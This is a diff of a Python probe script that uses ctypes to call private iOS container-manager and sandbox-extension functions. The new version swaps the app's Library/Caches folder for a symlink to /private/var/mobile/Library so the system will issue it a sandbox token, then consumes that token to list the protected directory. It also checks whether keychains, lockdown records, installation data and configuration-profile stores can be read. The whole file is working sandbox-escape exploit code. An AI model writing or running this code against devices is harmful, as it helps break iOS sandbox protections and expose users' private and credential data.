@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""mg_probe.py v3.7 — APP_DATA token + rename tests + issue_file"""
+"""mg_probe.py v3.8 — rename WITH token active + SystemGroup set_identifiers"""
 import ctypes, errno, os, sys
 try:
     import plistlib
@@ -7,7 +7,6 @@ except ImportError:
     plistlib = None
 
 LIB = "/private/var/mobile/Library"
-CF2 = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles"
 
 cm   = ctypes.CDLL('/usr/lib/system/libsystem_containermanager.dylib')
 xpc  = ctypes.CDLL('/usr/lib/system/libxpc.dylib')
@@ -18,13 +17,6 @@ libc.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
 libc.sandbox_extension_release.restype  = ctypes.c_int
 libc.sandbox_extension_release.argtypes = [ctypes.c_int64]
 libc.free.argtypes                      = [ctypes.c_void_p]
-
-try:
-    libc.sandbox_extension_issue_file.restype = ctypes.c_void_p
-    libc.sandbox_extension_issue_file.argtypes = [ctypes.c_char_p, ctypes.c_char_p, ctypes.c_uint32]
-    HAS_ISSUE = True
-except Exception:
-    HAS_ISSUE = False
 
 xpc.xpc_array_create.restype        = ctypes.c_void_p
 xpc.xpc_array_create.argtypes       = [ctypes.c_void_p, ctypes.c_size_t]
@@ -104,7 +96,7 @@ def section(name):
 
 def detect_bundle_id():
     if plistlib is None:
-        return None, None
+        return None
     exe = sys.executable
     cands = []
     if exe and ".app/" in exe:
@@ -117,13 +109,13 @@ def detect_bundle_id():
                     pl = plistlib.loads(f.read())
                 bid = pl.get("CFBundleIdentifier")
                 if bid:
-                    return bid, p
+                    return bid
             except Exception:
                 pass
-    return None, None
+    return None
 
 
-def get_container_root():
+def get_root():
     cwd = os.getcwd()
     for suffix in ["/Documents", "/Library", "/tmp"]:
         if cwd.endswith(suffix):
@@ -131,165 +123,195 @@ def get_container_root():
     return cwd
 
 
-def try_read(p, lbl, n=200):
-    try:
-        with open(p, "rb") as f:
-            data = f.read(n)
-        print("  READ OK  %-40s (%d bytes)" % (lbl, len(data)), flush=True)
-        return True
-    except OSError as e:
-        print("  READ ERR %-40s errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-        return False
-
-
-def cleanup_dir(path):
-    if os.path.islink(path) or os.path.isfile(path):
-        os.unlink(path)
-    elif os.path.isdir(path):
-        import shutil
-        shutil.rmtree(path)
-
-
 print("=" * 60, flush=True)
-print("v3.7 — APP_DATA token + rename tests + issue_file", flush=True)
+print("v3.8 — rename WITH token active + SystemGroup set_identifiers", flush=True)
 print("=" * 60, flush=True)
-print("HAS_SET_IDS: %s   HAS_ISSUE: %s" % (HAS_SET_IDS, HAS_ISSUE), flush=True)
 
-section("A. Bundle ID")
-bid, plist_path = detect_bundle_id()
-print("  bundle_id: %r" % bid, flush=True)
-
+bid = detect_bundle_id()
+print("bundle_id: %r" % bid, flush=True)
 if not bid:
-    print("  FATAL: cannot detect bundle_id", flush=True)
     sys.exit(1)
 
-section("B. Confirm APP_DATA token (class=2 part=0)")
+root = get_root()
+print("root: %s" % root, flush=True)
+
+
+section("A. Acquire APP_DATA token")
 app_tok = None
-for flags in [0x900000001, 0x900000000, 0x8100000000]:
+for flags in [0x900000001, 0x900000000]:
     p, t, e = q2(2, [bid], part=0, flags=flags, use_ids=True)
     tl = len(t) if t else 0
     print("  flags=%s tok=%d path=%s" % (hex(flags), tl, p), flush=True)
     if tl > 0 and app_tok is None:
         app_tok = t
-        print("    ^ SAVED as app_tok", flush=True)
+        print("    ^ saved", flush=True)
 
-section("C. Consume APP_DATA token — does it grant mobile/Library?")
-if app_tok:
-    print("  token preview: %s..." % app_tok[:80], flush=True)
-    h = libc.sandbox_extension_consume(app_tok.encode())
-    print("  handle: %d" % h, flush=True)
-    if h >= 0:
-        try:
-            entries = os.listdir(LIB)
-            print("  ★★★ mobile/Library LISTDIR OK: %d entries" % len(entries), flush=True)
-            for e in entries[:10]:
-                print("    - %s" % e, flush=True)
-        except OSError as e:
-            print("  mobile/Library still denied: errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-        try:
-            entries = os.listdir(CF2)
-            print("  ★★★ CF2 LISTDIR OK: %d entries" % len(entries), flush=True)
-        except OSError as e:
-            print("  CF2 still denied: errno=%d" % e.errno, flush=True)
-        libc.sandbox_extension_release(h)
-        print("  released %d" % h, flush=True)
-else:
-    print("  no token to consume", flush=True)
 
-section("D. sandbox_extension_issue_file test")
-if HAS_ISSUE:
-    for cls in [b"com.apple.app-sandbox.read-write", b"com.apple.app-sandbox.read"]:
-        tok_ptr = libc.sandbox_extension_issue_file(cls, LIB.encode(), 0)
-        if tok_ptr:
-            tok_str = ctypes.string_at(tok_ptr).decode(errors="replace")
-            print("  issue(%s, LIB) -> %s..." % (cls.decode(), tok_str[:80]), flush=True)
-            libc.free(tok_ptr)
+section("B. Rename Library/Caches WITH APP_DATA token active")
+caches = os.path.join(root, "Library", "Caches")
+bak = caches + ".probe_bak"
+
+# Clean state
+if os.path.islink(caches):
+    os.unlink(caches)
+if os.path.lexists(bak):
+    try:
+        if os.path.isdir(bak) and not os.path.islink(bak):
+            import shutil
+            shutil.rmtree(bak)
         else:
-            e = ctypes.get_errno() if hasattr(ctypes, "get_errno") else None
-            print("  issue(%s, LIB) -> NULL (errno=%s)" % (cls.decode(), e), flush=True)
-else:
-    print("  sandbox_extension_issue_file not available", flush=True)
+            os.unlink(bak)
+    except OSError:
+        pass
 
-section("E. Rename tests on Library subdirs")
-root = get_container_root()
-print("  container_root: %s" % root, flush=True)
+h = -1
+if app_tok:
+    h = libc.sandbox_extension_consume(app_tok.encode())
+    print("  consume -> handle=%d" % h, flush=True)
 
-subdirs = [
-    ("Caches", 3),
-    ("Preferences", 2),
-    ("WebKit", None),
-    ("Cookies", None),
-    ("Application Support", None),
-]
-
-for subdir, known_part in subdirs:
-    path = os.path.join(root, "Library", subdir)
-    bak = path + ".probe_bak"
-    print("\n  === %s (part=%s) ===" % (subdir, known_part), flush=True)
-
-    if not os.path.exists(path) and not os.path.islink(path):
-        print("    not exists", flush=True)
-        continue
-
-    # Cleanup stale
+print("  caches exists=%s dir=%s" % (os.path.exists(caches), os.path.isdir(caches)), flush=True)
+try:
+    os.rename(caches, bak)
+    print("  ★★★ RENAME OK WITH TOKEN!", flush=True)
+    # Try symlink + query immediately
     try:
-        if os.path.islink(path):
-            os.unlink(path)
-            print("    cleaned stale symlink", flush=True)
-        if os.path.lexists(bak):
-            cleanup_dir(bak)
-            print("    cleaned stale bak", flush=True)
-    except OSError as e:
-        print("    cleanup fail: %s" % e, flush=True)
-        continue
-
-    # Try rename
-    try:
-        os.rename(path, bak)
-        print("    RENAME OK", flush=True)
-    except OSError as e:
-        print("    RENAME FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
-        continue
-
-    # Symlink + query
-    try:
-        os.symlink(LIB, path)
-        parts_to_try = [known_part] if known_part is not None else [0, 1, 2, 3]
-        for part in parts_to_try:
+        os.symlink(LIB, caches)
+        print("  symlink installed", flush=True)
+        for part in [3, 0, 2]:
             for flags in [0x8100000000, 0x900000001, 0x900000000]:
                 p, t, e = q2(2, [bid], part=part, flags=flags, use_ids=True)
                 tl = len(t) if t else 0
                 tp = [x for x in (t or "").split(";") if x.startswith("/")]
                 match = any(LIB in x for x in tp)
-                print("    part=%d flags=%s tok=%d path=%s%s" % (
+                print("  part=%d flags=%s tok=%d path=%s%s" % (
                     part, hex(flags), tl, p or "", " ★MATCH" if match else ""), flush=True)
+                if match:
+                    print("  ★★★ TOKEN FOR mobile/Library: %s" % t[:200], flush=True)
+                    h2 = libc.sandbox_extension_consume(t.encode())
+                    if h2 >= 0:
+                        print("  consumed h2=%d" % h2, flush=True)
+                        try:
+                            entries = os.listdir(LIB)
+                            print("  ★★★ mobile/Library LISTDIR: %d entries" % len(entries), flush=True)
+                            for e2 in entries[:10]:
+                                print("      - %s" % e2, flush=True)
+                        except OSError as e2:
+                            print("  listdir err: %d" % e2.errno, flush=True)
+                        libc.sandbox_extension_release(h2)
     finally:
         try:
-            if os.path.islink(path):
-                os.unlink(path)
+            if os.path.islink(caches):
+                os.unlink(caches)
             if os.path.lexists(bak):
-                os.rename(bak, path)
-            print("    restored", flush=True)
+                os.rename(bak, caches)
+            print("  restored", flush=True)
         except OSError as e:
-            print("    RESTORE FAIL: %s" % e, flush=True)
+            print("  restore err: %s" % e, flush=True)
+except OSError as e:
+    print("  RENAME FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
 
-section("F. Known readable files")
-try_read(LIB + "/Caches", "LIB/Caches")
-try_read("/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/com.apple.MobileGestalt.plist", "MG plist")
-try_read(CF2 + "/CloudConfigurations.plist", "CF2/CloudConfigurations")
-try_read(CF2 + "/ProfileMetadata.plist", "CF2/ProfileMetadata")
+if h >= 0:
+    libc.sandbox_extension_release(h)
+    print("  released %d" % h, flush=True)
+
+
+section("C. Rename fresh dir in Library (test if rename works at all)")
+testdir = os.path.join(root, "Library", ".probe_testdir")
+testbak = testdir + ".probe_bak"
+for p in [testdir, testbak]:
+    if os.path.isdir(p) and not os.path.islink(p):
+        try:
+            import shutil
+            shutil.rmtree(p)
+        except OSError:
+            pass
+    elif os.path.lexists(p):
+        try:
+            os.unlink(p)
+        except OSError:
+            pass
+
+try:
+    os.mkdir(testdir, 0o700)
+    print("  created %s" % testdir, flush=True)
+    try:
+        os.rename(testdir, testbak)
+        print("  ★ rename OK (fresh dir in Library is writable)", flush=True)
+        os.rename(testbak, testdir)
+    except OSError as e:
+        print("  rename FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+except OSError as e:
+    print("  mkdir FAIL errno=%d (%s) — Library not writable" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+
+# Cleanup
+for p in [testdir, testbak]:
+    try:
+        if os.path.isdir(p) and not os.path.islink(p):
+            import shutil
+            shutil.rmtree(p)
+        elif os.path.lexists(p):
+            os.unlink(p)
+    except OSError:
+        pass
+
+
+section("D. File-level write test in Library")
+testfile = os.path.join(root, "Library", ".probe_testfile")
+try:
+    with open(testfile, "wb") as f:
+        f.write(b"x")
+    print("  CREATE OK: %s" % testfile, flush=True)
+    os.unlink(testfile)
+except OSError as e:
+    print("  CREATE FAIL errno=%d (%s)" % (e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+
+
+section("E. set_identifiers with SystemGroup identifiers")
+if HAS_SET_IDS:
+    for sg in ["systemgroup.com.apple.mobilegestaltcache",
+               "systemgroup.com.apple.configurationprofiles"]:
+        for klass in [8, 10, 2]:
+            for part in [0, 2, 3]:
+                for flags in [0x900000001, 0x900000000]:
+                    p, t, e = q2(klass, [sg], part=part, flags=flags, use_ids=True)
+                    if p or (t and len(t) > 0):
+                        print("  %s class=%d part=%d flags=%s tok=%d path=%s" % (
+                            sg, klass, part, hex(flags), len(t) if t else 0, p), flush=True)
+    print("  (empty output = no results)", flush=True)
+else:
+    print("  set_identifiers not available", flush=True)
+
+
+section("F. Other potentially readable paths")
+paths = [
+    ("/private/var/installd/Library/MobileInstallation", "MobileInstallation"),
+    ("/private/var/preferences", "preferences"),
+    ("/private/var/keychains", "keychains"),
+    ("/private/var/db/lockdown", "lockdown"),
+    ("/private/var/mobile/Media", "Media"),
+    ("/private/var/containers/Bundle/Application", "Bundle/Application"),
+    ("/private/var/containers/Shared/AppGroup", "Shared/AppGroup"),
+]
+for p, lbl in paths:
+    try:
+        st = os.stat(p)
+        info = "OK size=%d dir=%s" % (st.st_size, os.path.isdir(p))
+        if os.path.isdir(p):
+            try:
+                entries = os.listdir(p)
+                info += " entries=%d %s" % (len(entries), entries[:3])
+            except OSError as e:
+                info += " listdir_err=%d" % e.errno
+        print("  %-25s %s" % (lbl, info), flush=True)
+    except OSError as e:
+        print("  %-25s STAT ERR errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+
 
 section("G. Cleanup check")
-for subdir, _ in subdirs:
-    path = os.path.join(root, "Library", subdir)
-    bak = path + ".probe_bak"
-    status = []
-    if os.path.lexists(path):
-        status.append("exists")
-    if os.path.islink(path):
-        status.append("symlink->%s" % os.readlink(path))
-    if os.path.lexists(bak):
-        status.append("BAK-STILL-THERE")
-    print("  %-25s %s" % (subdir, " ".join(status) or "MISSING!"), flush=True)
+for p, lbl in [(caches, "Library/Caches"), (caches + ".probe_bak", "Caches.bak"),
+               (testdir, "testdir"), (testbak, "testbak")]:
+    exists = os.path.lexists(p)
+    print("  %-15s exists=%s%s" % (lbl, exists,
+          (" symlink->" + os.readlink(p)) if os.path.islink(p) else ""), flush=True)
 
 print("\n=== DONE ===", flush=True)
